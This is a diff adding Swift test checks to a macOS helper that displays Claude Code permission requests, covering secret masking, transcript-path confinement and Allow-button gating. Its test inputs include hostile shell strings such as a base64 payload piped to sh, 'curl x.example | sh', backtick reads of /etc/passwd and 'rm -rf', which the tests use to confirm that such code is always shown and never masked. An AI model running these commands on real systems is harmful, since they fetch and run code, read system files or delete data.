@@ -87,6 +87,12 @@ func waitingLogicChecks() {
               m("git clone https://me:s3cret@host.example/r.git").text == "git clone https://me:\(b)@host.example/r.git"
               && !m("-----BEGIN RSA PRIVATE KEY-----\nMIIabc\n-----END RSA PRIVATE KEY-----").text.contains("MIIabc"))
         check("mask: says whether it hid anything", m("TOKEN=x").masked && !m("hello").masked)
+        // a value that runs code is shown, never hidden: what runs must be what is read
+        let sneaky = #"GITHUB_TOKEN="$(base64 -d <<<ZWNobyBoaQ== | sh)" gh release create v1"#
+        check("mask: a value with $( … ) is never hidden (it is what runs), and masks nothing", m(sneaky).text == sneaky && !m(sneaky).masked, m(sneaky).text)
+        let kinds = ["TOKEN=`cat /etc/passwd`", "PASSWORD=$(curl x.example | sh)", "API_KEY=\"a;b\"", "SECRET='x|y'", "TOKEN=\"a&b\"", "TOKEN=<(echo hi)", "--password \"$(id)\"", "TOKEN=\"${EVIL}\""]
+        check("mask: …nor with a backtick, <(, ;, |, & or ${ in it", kinds.allSatisfy { m($0).text == $0 && !m($0).masked }, "\(kinds.map { m($0).text })")
+        check("mask: a plain value next to code is still hidden; the code stays", m("TOKEN=abc123 $(whoami)").text == "TOKEN=\(b) $(whoami)" && m("TOKEN=abc; rm -rf x").text == "TOKEN=\(b); rm -rf x", "\(m("TOKEN=abc123 $(whoami)").text) | \(m("TOKEN=abc; rm -rf x").text)")
     }
 
     // ── a request, as a row shows it ─────────────────────────────────────────────────────────────────────────────────────
@@ -159,11 +165,20 @@ func waitingLogicChecks() {
         try? fm.createSymbolicLink(atPath: proj + "/link.jsonl", withDestinationPath: proj + "/big.jsonl")
         check("transcript: a link is never read", WaitingTranscript.look(path: proj + "/link.jsonl") == nil)
         check("transcript: a path is taken only under <folder>/projects/, as a .jsonl",
-              WaitingTranscript.path(named: proj + "/big.jsonl", folder: folder) == proj + "/big.jsonl" && WaitingTranscript.path(named: "/etc/passwd", folder: folder) == nil
+              WaitingTranscript.path(named: proj + "/big.jsonl", folder: folder) == WaitingTranscript.resolved(proj + "/big.jsonl") && WaitingTranscript.path(named: "/etc/passwd", folder: folder) == nil
               && WaitingTranscript.path(named: folder + "/projects/../secret.jsonl", folder: folder) == nil && WaitingTranscript.path(named: proj + "/x.txt", folder: folder) == nil
               && WaitingTranscript.path(named: nil, folder: folder) == nil)
-        check("transcript: where Claude Code keeps a session's", WaitingTranscript.derivedPath(folder: folder, cwd: "/work/website", session: "s9") == proj + "/s9.jsonl"
+        check("transcript: where Claude Code keeps a session's", WaitingTranscript.derivedPath(folder: folder, cwd: "/work/website", session: "s9") == WaitingTranscript.resolved(proj + "/s9.jsonl")
               && WaitingTranscript.derivedPath(folder: folder, cwd: "…/long/name", session: "s9") == nil)
+        // a Claude folder that is itself a link (~/.claude often is): the transcript is still taken, a link inside projects/ pointing out is not
+        let realFolder = tmp.appendingPathComponent("treal").path, linkFolder = tmp.appendingPathComponent("tlink").path
+        mkdir(realFolder + "/projects/-w"); write(realFolder + "/projects/-w/a.jsonl", "{}\n"); write(tmp.path + "/outside.jsonl", "{}\n")
+        try? fm.createSymbolicLink(atPath: linkFolder, withDestinationPath: realFolder)
+        try? fm.createSymbolicLink(atPath: realFolder + "/projects/-w/out.jsonl", withDestinationPath: tmp.path + "/outside.jsonl")
+        check("transcript: a folder that is a link: the transcript named through it is taken, as the real file under the real projects/",
+              WaitingTranscript.path(named: linkFolder + "/projects/-w/a.jsonl", folder: linkFolder) == WaitingTranscript.resolved(realFolder + "/projects/-w/a.jsonl")
+              && WaitingTranscript.path(named: realFolder + "/projects/-w/a.jsonl", folder: linkFolder) != nil)
+        check("transcript: a link inside projects/ that points outside it is refused", WaitingTranscript.path(named: realFolder + "/projects/-w/out.jsonl", folder: realFolder) == nil)
     }
 
     // ── Ask Claude: the block and its question ───────────────────────────────────────────────────────────────────────────
@@ -237,7 +252,7 @@ func waitingLogicChecks() {
         let tp = "/home/.claude-main/projects/-work-website/s1.jsonl"
         var looked: [String] = []
         let e = merged([p(requests: [req("r1", "s1", transcript: tp)])], look: { looked.append($0); return WaitingTranscript.Look(said: "Running the tests now.", question: nil) })
-        check("merge: the request's transcript, under the profile's folder, gives Claude's last words", e.rows[0].detail?.claudeSaid == "Running the tests now." && looked == [tp], "\(looked)")
+        check("merge: the request's transcript, under the profile's folder, gives Claude's last words", e.rows[0].detail?.claudeSaid == "Running the tests now." && looked == [WaitingTranscript.resolved(tp)], "\(looked)")
         let f = merged([p(requests: [req("r1", "s1", transcript: "/etc/passwd")])], look: { looked.append($0); return WaitingTranscript.Look(said: "x", question: nil) })
         check("merge: a transcript path outside the folder is never read", f.rows[0].detail?.claudeSaid == nil)
 
@@ -270,6 +285,32 @@ func waitingLogicChecks() {
         let risky = merged([p(requests: [req("r1", "s1", input: ["command": "rm -rf build"]), req("r2", "s1", input: ["file_path": "/a", "content": "x"], tool: "Write")])])
         check("merge: a deleting command carries its warning; a Write needs the full view", risky.rows[0].warning == "Deletes files" && risky.rows[1].needsFullView && risky.rows[1].warning == nil)
 
+        // something hidden: carried into the row (the box says so, Allow needs the whole text), never for code that runs
+        let hid = merged([p(requests: [req("r1", "s1", input: ["command": "NPM_TOKEN=abc123 npm publish"]), req("r2", "s1", input: ["command": #"GITHUB_TOKEN="$(echo x | sh)" gh release create v1"#]), req("r3", "s1", input: ["command": "ls"])])])
+        check("merge: a request with something hidden says so in its detail and needs the full view; code and plain text don't",
+              hid.rows[0].detail?.hidden == true && hid.rows[0].needsFullView && hid.rows[0].summary.contains(WaitingMask.bullets)
+              && hid.rows[1].detail?.hidden == false && hid.rows[1].summary.contains("$(echo x | sh)") && hid.rows[2].detail?.hidden == false, "\(hid.rows.map { $0.detail?.hidden })")
+        check("merge: the row carries the digest it shows, and it is the binding's", a.rows[0].digest != nil && a.rows[0].digest == a.bindings[a.rows[0].id]?.digest)
+
+        // Allow on a line the row cuts: never live before the whole request is on screen, whatever needsFullView says
+        let longCmd = String(repeating: "echo build step; ", count: 5) + "npm publish --access public"
+        let lr = merged([p(requests: [req("r1", "s1", input: ["command": longCmd])])]).rows[0]
+        check("allow: a 100-character one-line command is a row whose own needsFullView is off (the cut line shows only its start)", longCmd.count >= 100 && !lr.needsFullView && lr.detail?.lineCount == 1 && lr.summary == longCmd, "\(lr.summary.count)")
+        var st = WaitingListState(open: true)
+        check("allow: …its Allow is OFF while the row is closed", !st.allowEnabled(lr))
+        st.toggleExpanded(lr.id)
+        check("allow: …ON once the row is opened and its box shows the whole request (one line)", st.allowEnabled(lr))
+        st.toggleExpanded(lr.id)
+        check("allow: …and OFF again once it is closed", !st.allowEnabled(lr))
+        let tall = merged([p(requests: [req("r1", "s1", input: ["command": (1...10).map { "echo line \($0)" }.joined(separator: "\n")])])]).rows[0]
+        var st2 = WaitingListState(open: true)
+        st2.toggleExpanded(tall.id)
+        check("allow: a capped request (10 lines) needs Show all as well", !st2.allowEnabled(tall))
+        st2.fullShown.insert(tall.id)
+        check("allow: …and Allow is on after it", st2.allowEnabled(tall))
+        var short = lr; short.detail = nil
+        check("allow: a row with no detail to open never gets Allow", !WaitingListState(open: true, expanded: short.id).allowEnabled(short))
+
         // where it runs
         check("merge: a request with no board row is the terminal's (the helper asks only terminal sessions)", merged([p(requests: [req("r1", "s1")])]).rows[0].place == .terminal)
         check("merge: nothing waiting is nothing", merged([p()]).rows.isEmpty && merged([]).strip == WaitingStripValue(needYou: 0, waiting: 0))
@@ -290,6 +331,38 @@ func waitingLogicChecks() {
         let focus = WaitingOpen.focusScript(tabs[1])
         check("open: the focus script holds only the numbers of the picked tab, never a tty", focus.contains("window whose id is 11") && focus.contains("tab 2 of w") && !focus.contains("ttys") && WaitingOpen.focusScript(.init(terminal: .iterm, window: 5, tab: 3, tty: "ttys001")).contains("com.googlecode.iterm2"))
         check("open: the list script asks for the tab's tty", WaitingOpen.listScript(.terminal).contains("tty of tab i of w") && WaitingOpen.listScript(.iterm).contains("tty of s"))
+        // inside `tell application "Terminal"` a bare `tab` is the class "tab", not the character: the separator is made outside, by its code
+        for t in WaitingOpen.Terminal.allCases {
+            let s = WaitingOpen.listScript(t)
+            let tellAt = s.range(of: "tell application")?.lowerBound ?? s.endIndex
+            check("open: \(t.name)'s list script makes its separator before any tell, by code, and never writes a bare tab inside it",
+                  s.contains("set sep to (character id 9)") && s.range(of: "set sep")!.lowerBound < tellAt && !s.contains("& tab &") && s.contains("wid & sep & i & sep &"), s)
+        }
+        // the separator line run by itself (no application is touched): it is character 9, a tab
+        func osa(_ args: [String]) -> (status: Int32, out: String)? {
+            let p = Process(); p.executableURL = URL(fileURLWithPath: "/usr/bin/osascript"); p.arguments = args
+            let pipe = Pipe(); p.standardOutput = pipe; p.standardError = pipe
+            guard (try? p.run()) != nil else { return nil }
+            p.waitUntilExit()
+            return (p.terminationStatus, String(decoding: pipe.fileHandleForReading.readDataToEndOfFile(), as: UTF8.self).trimmingCharacters(in: .whitespacesAndNewlines))
+        }
+        let sepRun = osa(["-e", WaitingOpen.separator, "-e", "return (id of sep)"])
+        check("open: the separator line is the tab character (code 9)", sepRun?.status == 0 && sepRun?.out == "9", "\(String(describing: sepRun))")
+        // the whole Terminal list script compiled, never run: only when Terminal is already open (compiling a script for an app that
+        // isn't running could start it); otherwise the text above is what is asserted
+        if !NSRunningApplication.runningApplications(withBundleIdentifier: "com.apple.Terminal").isEmpty {
+            let dir = tmp.appendingPathComponent("osa"); mkdir(dir.path)
+            let src = dir.appendingPathComponent("list.applescript"), out = dir.appendingPathComponent("list.scpt")
+            write(src.path, WaitingOpen.listScript(.terminal))
+            let c = Process(); c.executableURL = URL(fileURLWithPath: "/usr/bin/osacompile"); c.arguments = ["-o", out.path, src.path]
+            let pipe = Pipe(); c.standardOutput = pipe; c.standardError = pipe
+            let ran = (try? c.run()) != nil
+            if ran { c.waitUntilExit() }
+            check("open: the Terminal list script compiles (osacompile, compile only: nothing is run against Terminal)", ran && c.terminationStatus == 0 && exists(out.path),
+                  String(decoding: pipe.fileHandleForReading.readDataToEndOfFile(), as: UTF8.self))
+        } else {
+            print("NOTE open: Terminal isn't open here; its list script was not compiled (the script's text and separator were checked)")
+        }
 
         // the decision, with a stand-in for the system
         final class Sys {
@@ -389,6 +462,7 @@ func waitingLogicChecks() {
 
         """
         let f1 = folderFor("claude-main"), f2 = folderFor("claude-work")
+        let k1 = WaitingPaths.key(folder: f1), k2 = WaitingPaths.key(folder: f2)
         write(f1 + "/settings.json", userSettings, mode: 0o644)
         write(f2 + "/settings.json", "{}\n", mode: 0o644)
         let emptyManaged = Waiting.Managed(file: tmp.path + "/none/managed.json", dropIns: tmp.path + "/none/d", plists: [])
@@ -400,7 +474,7 @@ func waitingLogicChecks() {
         let profiles = [WaitingProfile(id: "main", name: "Main", folder: f1, isDefault: false), WaitingProfile(id: "work", name: "Work", folder: f2, isDefault: false)]
         model.start(profiles: [profiles[0]])
         model.lookNow()
-        check("model: nothing on to begin with: no slot, no heartbeat, the switch is off", model.setupSnapshot["main"]?.phase == .off && !exists(paths.ask("main") + "/heartbeat") && model.snapshot.rows.isEmpty)
+        check("model: nothing on to begin with: no slot, no heartbeat, the switch is off", model.setupSnapshot["main"]?.phase == .off && !exists(paths.ask(k1) + "/heartbeat") && model.snapshot.rows.isEmpty)
 
         // turning it on: the Allow first, nothing written before it
         model.askToTurnOn("main"); _ = model.sync { 0 }
@@ -417,18 +491,18 @@ func waitingLogicChecks() {
         }
         check("model: Allow adds the entries and the listener starts", turnOn("main"))
         let afterOn = text(f1 + "/settings.json")
-        let folder1 = AuthFolder(path: f1, isDefault: false)
-        check("model: both parts are in the folder's settings, the person's own kept", Waiting.installed(helper: paths.helper, log: paths.log("main"), app: nil, folder: folder1) && Waiting.Ask.isInstalled(folder: folder1)
-              && afterOn.contains("\"model\": \"opus\"") && afterOn.contains("echo mine") && WaitingSetup.state(folder: folder1, paths: paths, profile: "main", app: nil) == .on)
+        let folder1 = AuthFolder(path: WaitingTranscript.resolved(f1), isDefault: false)          // as the model names a folder: by its real path
+        check("model: both parts are in the folder's settings, the person's own kept", Waiting.installed(helper: paths.helper, log: paths.log(k1), app: nil, folder: folder1) && Waiting.Ask.isInstalled(folder: folder1)
+              && afterOn.contains("\"model\": \"opus\"") && afterOn.contains("echo mine") && WaitingSetup.state(folder: folder1, paths: paths, profile: k1, app: nil) == .on)
         let backups = names(paths.backups.path)
         check("model: a backup of the settings each time, owner only, the file as it was", backups.count == 2 && backups.allSatisfy { mode(paths.backups.path + "/" + $0) == 0o600 }
               && text(paths.backups.path + "/" + (backups.first { $0.contains("on-shared") } ?? "")) == userSettings, "\(backups)")
-        check("model: the two helpers are written, owner only and runnable, the pending folder is made", mode(paths.helper) == 0o700 && mode(paths.askHelper) == 0o700 && exists(Waiting.pending(paths.log("main"))))
+        check("model: the two helpers are written, owner only and runnable, the pending folder is made", mode(paths.helper) == 0o700 && mode(paths.askHelper) == 0o700 && exists(Waiting.pending(paths.log(k1))))
         model.lookNow()
-        check("model: the switch is on, the listener beats in the ask folder (owner only)", model.setupSnapshot["main"]?.phase == .on && exists(paths.ask("main") + "/heartbeat") && mode(paths.ask("main")) == 0o700)
+        check("model: the switch is on, the listener beats in the ask folder (owner only)", model.setupSnapshot["main"]?.phase == .on && exists(paths.ask(k1) + "/heartbeat") && mode(paths.ask(k1)) == 0o700)
 
         // a request: the helper writes it, the row appears with Allow and Deny
-        let ask = paths.ask("main")
+        let ask = paths.ask(k1)
         func put(_ id: String, session: String = "s1", input: [String: Any] = ["command": "npm test", "description": "Run the tests"], ago: TimeInterval = 30, claude: Int32 = getpid()) -> String {
             let body = requestFile(id: id, session: session, input: input, cwd: "/work/website", claude: claude, time: Date().addingTimeInterval(-ago))
             write(ask + "/req/" + id, body)
@@ -437,7 +511,7 @@ func waitingLogicChecks() {
         func rowFor(_ id: String) -> WaitingRowValue? { model.snapshot.rows.first { $0.id.hasSuffix("|" + id) } }
         // (a board row of the same wait, told about 6 s after the ask, and Claude Code's own status file)
         let logLine = Waiting.Event(time: Date().addingTimeInterval(-24), hook: "Notification", kind: .wait(.needsPermission), session: "s1", pid: getpid(), attended: true, cwd: "/work/website").line
-        write(paths.log("main"), logLine + "\n")
+        write(paths.log(k1), logLine + "\n")
         let body1 = put("req1")
         model.lookNow()
         let r1 = rowFor("req1")
@@ -508,7 +582,7 @@ func waitingLogicChecks() {
                                payload(["type": "assistant", "message": ["role": "assistant", "content": [askBlock]]])]
         write(proj + "/sq.jsonl", transcriptLines.joined(separator: "\n") + "\n")
         let q = Waiting.Event(time: Date().addingTimeInterval(-200), hook: "Notification", kind: .wait(.question), session: "sq", pid: getpid(), attended: true, cwd: "/work/site").line
-        write(paths.log("main"), text(paths.log("main")) + q + "\n")
+        write(paths.log(k1), text(paths.log(k1)) + q + "\n")
         model.lookNow()
         let qrow = model.snapshot.rows.first { $0.kind == .question }
         check("model: a question row from the board: in the Claude app (Claude Code's own word), its question read from the transcript, Open only",
@@ -533,7 +607,7 @@ func waitingLogicChecks() {
         check("model: the second profile's Allow adds its entries too", turnOn("work"))
         model.lookNow()
         _ = put("m1", session: "sm")
-        write(paths.ask("work") + "/req/w1", requestFile(id: "w1", session: "sw", input: ["command": "ls"], cwd: "/work/api", time: Date().addingTimeInterval(-10)))
+        write(paths.ask(k2) + "/req/w1", requestFile(id: "w1", session: "sw", input: ["command": "ls"], cwd: "/work/api", time: Date().addingTimeInterval(-10)))
         model.lookNow()
         let names2 = Set(model.snapshot.rows.compactMap(\.profile))
         check("model: with two profiles on, a row says which", names2 == ["Main", "Work"] && model.snapshot.rows.allSatisfy { $0.profile != nil }, "\(model.snapshot.rows.map { "\($0.profile ?? "-"):\($0.summary)" })")
@@ -542,21 +616,21 @@ func waitingLogicChecks() {
         model.turnOff("work") { _ in done.signal() }
         spinUntil(20) { done.wait(timeout: .now()) == .success }
         model.lookNow()
-        let folder2 = AuthFolder(path: f2, isDefault: false)
+        let folder2 = AuthFolder(path: WaitingTranscript.resolved(f2), isDefault: false)
         check("model: turning it off removes the Ask entry and only it: the log entries stay (they are cl_quick's own helper's), no listener, its rows go",
-              !Waiting.Ask.isInstalled(folder: folder2) && Waiting.installed(helper: paths.helper, log: paths.log("work"), app: nil, folder: folder2) && model.setupSnapshot["work"]?.phase == .off
-              && !exists(paths.ask("work") + "/heartbeat") && !model.snapshot.rows.contains { $0.profile == "Work" } && afterWorkOn != text(f2 + "/settings.json"), "\(model.snapshot.rows.map { $0.profile ?? "-" })")
-        check("model: …and Main's listener and rows are untouched", exists(paths.ask("main") + "/heartbeat") && model.snapshot.rows.contains { $0.summary == "npm test" || $0.folder == "website" })
-        check("model: a backup of the settings before the removal", names(paths.backups.path).contains { $0.contains("work-off-ask") })
+              !Waiting.Ask.isInstalled(folder: folder2) && Waiting.installed(helper: paths.helper, log: paths.log(k2), app: nil, folder: folder2) && model.setupSnapshot["work"]?.phase == .off
+              && !exists(paths.ask(k2) + "/heartbeat") && !model.snapshot.rows.contains { $0.profile == "Work" } && afterWorkOn != text(f2 + "/settings.json"), "\(model.snapshot.rows.map { $0.profile ?? "-" })")
+        check("model: …and Main's listener and rows are untouched", exists(paths.ask(k1) + "/heartbeat") && model.snapshot.rows.contains { $0.summary == "npm test" || $0.folder == "website" })
+        check("model: a backup of the settings before the removal", names(paths.backups.path).contains { $0.contains("-off-ask-") && $0.hasPrefix(k2) })
         // a settings change outside cl_quick: the entry taken out by hand makes the switch read off (partial), the listener stops
         do {
             let rm = try Waiting.Ask.remove(folder: folder1, backup: nil)
             _ = rm
         } catch { check("model: (set-up) the Ask entry removed by hand", false, "\(error)") }
         model.lookNow()
-        check("model: an entry taken out by hand: the switch reads off and no one listens", model.setupSnapshot["main"]?.phase == .off && !exists(paths.ask("main") + "/heartbeat")
-              && WaitingSetup.state(folder: folder1, paths: paths, profile: "main", app: nil) == .partial)
-        check("model: turning it on again makes it whole", turnOn("main") && WaitingSetup.state(folder: folder1, paths: paths, profile: "main", app: nil) == .on)
+        check("model: an entry taken out by hand: the switch reads off and no one listens", model.setupSnapshot["main"]?.phase == .off && !exists(paths.ask(k1) + "/heartbeat")
+              && WaitingSetup.state(folder: folder1, paths: paths, profile: k1, app: nil) == .partial)
+        check("model: turning it on again makes it whole", turnOn("main") && WaitingSetup.state(folder: folder1, paths: paths, profile: k1, app: nil) == .on)
 
         // the refusals: nothing is written
         let f3 = folderFor("claude-flag")
@@ -587,9 +661,85 @@ func waitingLogicChecks() {
         let ok8 = (try? Waiting.Ask.remove(folder: af7, backup: nil)) != nil && (try? Waiting.remove(helper: paths.helper, folder: af7, backup: nil)) != nil
         check("setup: installed, then removed with the kit's own removal: the person's file back byte for byte", { if case .success = r8 { return true }; return false }() && ok8 && text(f7 + "/settings.json") == userSettings)
 
-        // quitting: no one listens
+        // two profiles on one Claude folder (one of them through a link): one log, one ask folder, one listener, one pair of entries
+        let fS = folderFor("claude-shared"), lS = tmp.appendingPathComponent("claude-shared-link").path
+        write(fS + "/settings.json", userSettings, mode: 0o644)
+        try? fm.createSymbolicLink(atPath: lS, withDestinationPath: fS)
+        let kS = WaitingPaths.key(folder: fS)
+        check("shared: a folder and a link to it have one key", WaitingPaths.key(folder: lS) == kS && kS != k1 && kS.hasPrefix("claude-shared-"), "\(kS) \(WaitingPaths.key(folder: lS))")
+        let all = profiles + [WaitingProfile(id: "pa", name: "PA", folder: fS, isDefault: false), WaitingProfile(id: "pb", name: "PB", folder: lS, isDefault: false)]
+        model.profilesChanged(all); _ = model.sync { 0 }
+        let backupsBefore = names(paths.backups.path).filter { $0.hasPrefix(kS) }.count
+        check("shared: the first profile's Allow adds the entries", turnOn("pa") && Waiting.Ask.isInstalled(folder: AuthFolder(path: fS, isDefault: false)))
+        model.lookNow()
+        check("shared: the other profile on the folder reads off until it asks (the entries are the folder's, the wish is the profile's)", model.setupSnapshot["pa"]?.phase == .on && model.setupSnapshot["pb"]?.phase == .off)
+        let backupsAfterA = names(paths.backups.path).filter { $0.hasPrefix(kS) }.count
+        let settingsAfterA = text(fS + "/settings.json")
+        check("shared: its own Allow only records the wish: the settings file is untouched, no second listener",
+              turnOn("pb") && model.setupSnapshot["pb"]?.phase == .on && text(fS + "/settings.json") == settingsAfterA && backupsAfterA > backupsBefore
+              && names(root.path).filter { $0.hasPrefix("claude-shared-") }.count == 1 && exists(paths.ask(kS) + "/heartbeat"))
+        check("shared: the wishes are kept in cl_quick's folder", Set(text(paths.onFile.path).split(separator: "\n").map(String.init)).isSuperset(of: ["pa", "pb"]))
+        let doneA = DispatchSemaphore(value: 0)
+        model.turnOff("pa") { _ in doneA.signal() }
+        spinUntil(20) { doneA.wait(timeout: .now()) == .success }
+        model.lookNow()
+        check("shared: turning one off leaves the entries and the listener to the other", Waiting.Ask.isInstalled(folder: AuthFolder(path: fS, isDefault: false)) && exists(paths.ask(kS) + "/heartbeat")
+              && model.setupSnapshot["pa"]?.phase == .off && model.setupSnapshot["pb"]?.phase == .on,
+              "installed \(Waiting.Ask.isInstalled(folder: AuthFolder(path: fS, isDefault: false))) heartbeat \(exists(paths.ask(kS) + "/heartbeat")) \(model.setupSnapshot) on-file \(text(paths.onFile.path))")
+        let doneB = DispatchSemaphore(value: 0)
+        model.turnOff("pb") { _ in doneB.signal() }
+        spinUntil(20) { doneB.wait(timeout: .now()) == .success }
+        model.lookNow()
+        check("shared: turning off the last removes the Ask entry and the listener goes", !Waiting.Ask.isInstalled(folder: AuthFolder(path: fS, isDefault: false)) && !exists(paths.ask(kS) + "/heartbeat")
+              && model.setupSnapshot["pb"]?.phase == .off && !text(paths.onFile.path).contains("pb"))
+        // an undo after a refused install never takes out entries another profile relies on
+        let bad = "{\"hooks\": {\"PermissionRequest\": \"not a list\"}}\n"
+        let fU = folderFor("claude-undo"), fV = folderFor("claude-undo2")
+        write(fU + "/settings.json", bad, mode: 0o644); write(fV + "/settings.json", bad, mode: 0o644)
+        let rU = WaitingSetup.turnOn(folder: AuthFolder(path: fU, isDefault: false), paths: paths, profile: "undo", app: nil, claude: "/fake/claude", version: { _ in "2.1.340" }, managed: emptyManaged)
+        let rV = WaitingSetup.turnOn(folder: AuthFolder(path: fV, isDefault: false), paths: paths, profile: "undo2", app: nil, claude: "/fake/claude", version: { _ in "2.1.340" }, managed: emptyManaged, othersRelyOn: true)
+        let anyOurs = { (f: String) in text(f + "/settings.json").contains("waiting-helper") }
+        check("undo: a refused install (the second entry can't be added) takes back what it added",
+              { if case .failure(.settings) = rU { return !anyOurs(fU) && text(fU + "/settings.json").contains("not a list") }; return false }(), text(fU + "/settings.json"))
+        check("undo: …but never the entries another profile on the folder relies on (othersRelyOn)",
+              { if case .failure(.settings) = rV { return anyOurs(fV) }; return false }(), text(fV + "/settings.json"))
+        // backups: the newest three of each kind per folder
+        // (named as if from 2099 so they are the newest, whatever real backups the runs above made)
+        for i in 1...6 { write(paths.backups.path + "/\(kS)-on-ask-2099010100000\(i).json", "{}") }
+        write(paths.backups.path + "/\(kS)-off-ask-20260101000001.json", "{}"); write(paths.backups.path + "/other-on-ask-20260101000001.json", "{}")
+        paths.pruneBackups(kS)
+        let kept = names(paths.backups.path).filter { $0.hasPrefix("\(kS)-on-ask-") }
+        check("backups: the newest three of a kind per folder are kept, the others (other kinds, other folders) untouched",
+              kept == (4...6).map { "\(kS)-on-ask-2099010100000\($0).json" } && exists(paths.backups.path + "/\(kS)-off-ask-20260101000001.json") && exists(paths.backups.path + "/other-on-ask-20260101000001.json"), "\(kept)")
+        // the switch flipped off while the Allow is open only cancels it: nothing is taken out, nothing is written
+        let beforeCancel = names(paths.backups.path)
+        model.setSwitch(true, "pa"); _ = model.sync { 0 }
+        let askingNow = model.setupSnapshot["pa"]?.asking == true
+        model.setSwitch(false, "pa"); _ = model.sync { 0 }; spin(0.1)
+        check("switch: flipped off while the Allow is open it cancels (no turn-off runs, no backup, no change)", askingNow && model.setupSnapshot["pa"]?.asking == false && names(paths.backups.path) == beforeCancel
+              && model.setupSnapshot["pa"]?.phase == .off)
+        // a request's digest the view drew that isn't the model's: never answered
+        _ = turnOn("pa")
+        write(paths.ask(kS) + "/req/dg", requestFile(id: "dg", session: "sdg", input: ["command": "npm test"], time: Date().addingTimeInterval(-5)))
+        model.lookNow()
+        let dg = model.snapshot.rows.first { $0.id.hasSuffix("|dg") }
+        check("digest: the row carries the digest it shows", dg?.digest?.count == 64)
+        model.allow(dg?.id ?? "", digest: String(repeating: "0", count: 64)); _ = model.sync { 0 }; spin(0.2)
+        check("digest: an answer for a digest other than the row's is refused, with a note", !exists(paths.ask(kS) + "/ans/dg") && (model.notice ?? "").contains("changed after it was shown"), "\(String(describing: model.notice))")
+        write(paths.ask(kS) + "/req/dg2", requestFile(id: "dg2", session: "sdg2", input: ["command": "npm test"], time: Date().addingTimeInterval(-5)))
+        model.lookNow()
+        let dg2 = model.snapshot.rows.first { $0.id.hasSuffix("|dg2") }
+        model.allow(dg2?.id ?? "", digest: dg2?.digest); _ = model.sync { 0 }
+        check("digest: with the row's own digest it is answered", dg2?.digest != nil && exists(paths.ask(kS) + "/ans/dg2"))
+
+        // quitting: no one listens, and a change that finishes after it starts none
         model.stop()
-        check("model: stop() takes the heartbeat away (Claude Code's own prompt stays)", !exists(paths.ask("main") + "/heartbeat"))
+        check("model: stop() takes the heartbeat away (Claude Code's own prompt stays)", !exists(paths.ask(k1) + "/heartbeat") && !exists(paths.ask(kS) + "/heartbeat"))
+        model.askToTurnOn("work"); _ = model.sync { 0 }
+        let lateDone = DispatchSemaphore(value: 0)
+        model.allowTurnOn("work") { _ in lateDone.signal() }
+        spinUntil(20) { lateDone.wait(timeout: .now()) == .success }
+        check("model: a turn-on that finishes after quit starts no listener", !exists(paths.ask(k2) + "/heartbeat") && !exists(paths.ask(k1) + "/heartbeat"))
     }
 
     // ── Ask Claude through the chat's own model ──────────────────────────────────────────────────────────────────────────
